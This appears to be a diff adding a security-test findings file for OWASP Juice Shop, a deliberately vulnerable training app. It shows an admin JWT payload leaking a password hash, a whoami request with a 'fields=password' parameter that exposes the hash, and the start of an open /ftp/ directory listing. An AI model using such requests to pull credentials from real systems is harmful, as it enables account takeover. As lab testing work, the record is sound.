@@ -1,0 +1,41 @@
+=== S1: JWT from admin login contains password hash ===
+{
+ "data": {
+  "id": 1,
+  "username": "",
+  "email": "admin@juice-sh.op",
+  "password": "0192023a7bbd73250516f069df18b500",
+  "role": "admin",
+  "deluxeToken": "",
+  "lastLoginIp": "",
+  "profileImage": "assets/public/images/uploads/defaultAdmin.png",
+  "totpSecret": "",
+  "isActive": true,
+  "createdAt": "2026-10-16 16:01:10.913 +00:00",
+  "updatedAt": "2026-10-16 16:01:10.913 +00:00",
+  "deletedAt": null
+ },
+ "bid": 1,
+ "iat": 1792167509
+}
+
+=== S2: /rest/user/whoami?fields=password ===
+{"user":{"password":"0192023a7bbd73250516f069df18b500"}}
+
+=== S3: /ftp/ directory listing (first lines) ===
+<!DOCTYPE html>
+<html>
+  <head>
+    <meta charset='utf-8'> 
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+    <title>listing directory /ftp/</title>
+    <style>* {
+  margin: 0;
+  padding: 0;
+  outline: 0;
+}
+
+body {
+  padding: 80px 100px;
+  font: 13px "Helvetica Neue", "Lucida Grande", "Arial";
+  background: #ECE9E9 -webkit-gradien
